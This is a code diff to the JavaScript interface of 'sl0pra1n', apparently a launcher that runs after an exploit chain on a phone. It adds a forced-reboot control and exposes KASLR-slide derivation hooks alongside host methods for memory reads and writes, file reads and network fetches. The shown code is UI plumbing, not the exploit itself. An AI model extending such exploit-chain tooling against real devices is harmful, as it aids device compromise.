+    kaslrBusy = false;
+    refreshKaslrStatus();
+  }
 }
 function doSysListLive() {
   outReset("hbOut3", "window.sys methods...");
@@ -4709,28 +6915,39 @@ function renderDevice() {
     '<div class="card">' +
       '<div class="about-head">' +
         '<span class="icon icon-settings about-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg></span>' +
-        '<div><div class="about-name">sl0pra1n</div><div class="tiny">Version 2.0 · Post-chain launcher for the held page</div></div>' +
+        '<div><div class="about-name">sl0pra1n</div><div class="tiny">Version 3.1 · Post-chain launcher for the held page</div></div>' +
       '</div>' +
     '</div>' +
     '<div class="card">' +
       '<div class="row between"><h2 style="margin:0">Device Info</h2><span class="pill ' + (hosted ? "live" : "demo") + '" id="devBadge">' + (hosted ? "LIVE" : "DEMO") + '</span></div>' +
-      '<div class="tiny" id="devMode" style="margin-top:6px">' + (hosted
-        ? 'Live values read from the <b>held page</b> via <span class="mono">parent.__halfHost.getDeviceInfo()</span>.'
-        : 'Standalone demo — shows this standalone preview window, <b>not</b> the held device. Mount sl0pra1n on the held page for live values.') + '</div>' +
-      '<div class="btnrow"><button class="btn" id="devRefresh" type="button">Refresh</button></div>' +
+      '<div class="btnrow"><button class="btn danger" id="devReboot" type="button" disabled>Reboot device</button></div>' +
+      '<div class="tiny" id="rebootState" style="margin-top:6px"></div>' +
+      '<div id="rebootConfirm" style="display:none;margin-top:8px">' +
+        '<div class="tiny">This reboots the phone now. The held page/chain closes and any KASLR slide is invalidated.</div>' +
+        '<div class="btnrow"><button class="btn danger" id="rebootNow" type="button">Reboot now</button><button class="btn gray" id="rebootCancel" type="button">Cancel</button></div>' +
+      '</div>' +
+      '<div id="rebootForceBox" style="display:none;margin-top:8px">' +
+        '<div class="tiny" id="rebootForceMsg"></div>' +
+        '<label class="tiny"><input type="checkbox" id="rebootForceAck"> I understand: override the GOOD-boot lock / held-page marker</label>' +
+        '<div class="btnrow"><button class="btn danger" id="rebootForce" type="button" disabled>Reboot anyway (force)</button></div>' +
+      '</div>' +
       '<div id="devList" style="margin-top:10px"></div>' +
     '</div>' +
-    '<div class="card"><div class="row between" style="margin-bottom:4px"><h2 style="margin:0">Chain State</h2><span class="pill demo" id="setBadge">…</span></div><div id="setState"></div>' +
-      '<div class="btnrow"><button class="btn" id="setRefresh" type="button">Refresh</button></div>' +
-    '</div>' +
+    '<div class="card"><div class="row between" style="margin-bottom:4px"><h2 style="margin:0">Chain State</h2><span class="pill demo" id="setBadge">…</span></div><div id="setState"></div></div>' +
     '<div class="card"><h2>Host API</h2>' +
       '<div class="kv"><span class="k">Adapter</span><span class="v mono">parent.__halfHost</span></div>' +
-      '<div class="kv"><span class="k">Methods</span><span class="v mono">openFileBrowser · getChainLog · getStatus · getCapabilities · memRead · memWrite · getTargetFlags · copyText · netFetch · readFile · listFiles · postUrl · getDeviceInfo · snapshotPage</span></div>' +
+      '<div class="kv"><span class="k">Methods</span><span class="v mono">openFileBrowser · getChainLog · getStatus · getCapabilities · memRead · memWrite · getTargetFlags · copyText · netFetch · readFile · listFiles · postUrl · postJson · getDeviceInfo · snapshotPage</span></div>' +
       '<div class="kv"><span class="k">Mount</span><span class="v mono">tools/halfboard_inject.js</span></div>' +
     '</div>';
-  var dr = $("devRefresh"), sr = $("setRefresh");
-  if (dr) dr.addEventListener("click", function () { refreshDeviceUI(); });
-  if (sr) sr.addEventListener("click", function () { refreshStatusUI(); toast("Chain state refreshed"); });
+  var rb = $("devReboot"), rn = $("rebootNow"), rc = $("rebootCancel"),
+      rf = $("rebootForce"), rfa = $("rebootForceAck");
+  if (rb) rb.addEventListener("click", showRebootConfirm);
+  if (rn) rn.addEventListener("click", function () { doReboot(false); });
+  if (rc) rc.addEventListener("click", hideRebootConfirm);
+  if (rfa) rfa.addEventListener("change", function () {
+    var b = $("rebootForce"); if (b) b.disabled = !rfa.checked;
+  });
+  if (rf) rf.addEventListener("click", function () { doReboot(true); });
   updateSettingsState(lastStatus || readStatus());
   refreshDeviceUI();
 }
@@ -4738,6 +6955,116 @@ function afterDevice() {
   if (activeApp !== "settings") return;
   refreshDeviceUI();
   updateSettingsState(lastStatus || readStatus());
+  rebootRefreshUI();
+}
+var rebootStatus = null;
+var rebootStatusError = "";
+var rebootStatusLoading = false;
+var rebootInFlight = false;
+
+function hideRebootConfirm() {
+  var c = $("rebootConfirm"), f = $("rebootForceBox"), a = $("rebootForceAck"), b = $("rebootForce");
+  if (c) c.style.display = "none";
+  if (f) f.style.display = "none";
+  if (a) a.checked = false;
+  if (b) b.disabled = true;
+}
+
+function showRebootConfirm(forceMode) {
+  var c = $("rebootConfirm"), f = $("rebootForceBox");
+  if (forceMode) {
+    if (c) c.style.display = "none";
+    if (f) f.style.display = "block";
+    return;
+  }
+  if (f) f.style.display = "none";
+  if (c) c.style.display = "block";
+}
+
+function renderRebootUI() {
+  if (activeApp !== "settings") return;
+  var btn = $("devReboot"), state = $("rebootState");
+  if (!btn || !state) return;
+  var st = rebootStatus;
+  var hosted = isHosted();
+  var busy = !!(st && (st.busy || ["rebooting", "waiting_boot", "waiting_network"].indexOf(st.phase) >= 0));
+  var avail = !!(st && st.available === true && !busy && !rebootInFlight);
+  btn.disabled = !hosted || !avail;
+  var bits = [];
+  if (!hosted) bits.push("requires the held page and server");
+  else if (rebootStatusError) bits.push("unavailable: " + rebootStatusError);
+  else if (!st) bits.push(rebootStatusLoading ? "checking reboot availability…" : "reboot unavailable");
+  else if (busy) bits.push("reboot in progress: " + (st.phase || st.stage || "busy"));
+  else if (!st.available) bits.push("unavailable: " + (st.why || "no device"));
+  else {
+    bits.push("boot " + (st.boot_session_short || "—"));
+    if (st.lock && st.lock.blocked) bits.push("lock " + (st.lock.state || "blocked"));
+    if (st.hold && st.hold.present) bits.push("hold marker present");
+  }
+  if (st && (st.phase === "reattached" || st.phase === "failed")) {
+    bits.push(st.phase + (st.stage ? "/" + st.stage : "") +
+      (st.origin_changed ? " · new origin " + st.origin : ""));
+  }
+  if (st && st.error_code) bits.push(st.error_code + ": " + (st.message || ""));
+  if (rebootInFlight) bits.push("sending…");
+  state.textContent = bits.join(" · ");
+}
+
+function rebootRefreshUI() {
+  if (!isHosted()) { rebootStatus = null; rebootStatusError = ""; renderRebootUI(); return Promise.resolve(null); }
+  if (rebootStatusLoading) return Promise.resolve(rebootStatus);
+  rebootStatusLoading = true;
+  renderRebootUI();
+  var timeout = new Promise(function (resolve) {
+    setTimeout(function () { resolve({ ok: false, error: "timeout" }); }, 2500);
+  });
+  var req = hostCallAsync("netFetch", ["/api/reboot/status"], null);
+  return Promise.race([req, timeout]).then(function (r) {
+    rebootStatusLoading = false;
+    if (!r || !r.ok) {
+      rebootStatus = null;
+      rebootStatusError = (r && r.error === "timeout") ? "server did not answer" : "server unreachable";
+      renderRebootUI();
+      return null;
+    }
+    try {
+      rebootStatus = JSON.parse(r.body || r.preview || "null");
+      rebootStatusError = rebootStatus ? "" : "invalid response";
+    } catch (e) {
+      rebootStatus = null;
+      rebootStatusError = "invalid response";
+    }
+    renderRebootUI();
+    return rebootStatus;
+  });
+}
+
+function doReboot(force) {
+  if (rebootInFlight || !isHosted()) return;
+  rebootInFlight = true;
+  hideRebootConfirm();
+  renderRebootUI();
+  var body = { confirm: true, reason: "manual", force: !!force };
+  hostCallAsync("postJson", ["/api/reboot", body, { "X-W18-Action": "reboot" }], null).then(function (r) {
+    rebootInFlight = false;
+    var doc = null;
+    try { doc = JSON.parse((r && (r.responsePreview || r.body)) || "null"); } catch (e) {}
+    if (r && r.status === 202) {
+      toast("Reboot requested");
+      hideRebootConfirm();
+      return;
+    }
+    if (r && r.status === 409 && doc && (doc.code === "good_lock" || doc.code === "lock_corrupt" || doc.code === "hold_present")) {
+      var msg = $("rebootForceMsg");
+      if (msg) msg.textContent = (doc.message || doc.code) + (force ? " (force failed)" : "");
+      showRebootConfirm(true);
+      renderRebootUI();
+      return;
+    }
+    var st = $("rebootState");
+    if (st) st.textContent = "reboot failed: " + ((doc && (doc.code + ": " + doc.message)) || (r && r.error) || "no response");
+    renderRebootUI();
+  });
 }
 function devKv(k, v, mono) {
   return '<div class="kv"><span class="k">' + esc(k) + '</span><span class="v' + (mono ? " mono" : "") + '">' + esc(v == null || v === "" ? "—" : v) + '</span></div>';
@@ -6193,7 +8520,6 @@ function boot() {
   refreshClockDeviceInfo();
   setTimeout(autoCoreIpcUrl, AUTO_COREIPC_DELAY_MS);
   setInterval(updateClock, 1000);
-  setInterval(refreshStatusUI, 1000);
   /* small read-only hooks for validation and host integration */
   window.__halfState = {
     mode: isHosted() ? "host" : "demo",
@@ -6262,6 +8588,23 @@ function boot() {
       autoUrl: autoCoreIpcUrl,
       autoUrlTarget: AUTO_COREIPC_URL,
       autoUrlDelayMs: AUTO_COREIPC_DELAY_MS
+    },
+    kaslr: {
+      status: kaslrStatusInfo,
+      statusHtml: kaslrStatusHtml,
+      statsSummary: kaslrStatsSummary,
+      chainDetailLines: kaslrChainDetailLines,
+      methods: KASLR_HELP_METHODS,
+      refresh: refreshKaslrStatus,
+      gates: doKaslrGates,
+      containerPath: doKaslrContainer,
+      one: doKaslrOne,
+      help: doKaslrHelp,
+      derive: doKaslrDerive,
+      clearWords: doKaslrWordsClear,
+      words: kaslrWordsSnapshot,
+      deriveLast: function () { return kaslrDeriveLast; },
+      voteDecisive: kaslrVoteDecisive
     },
     openApp: openApp,
     closeApp: closeApp,
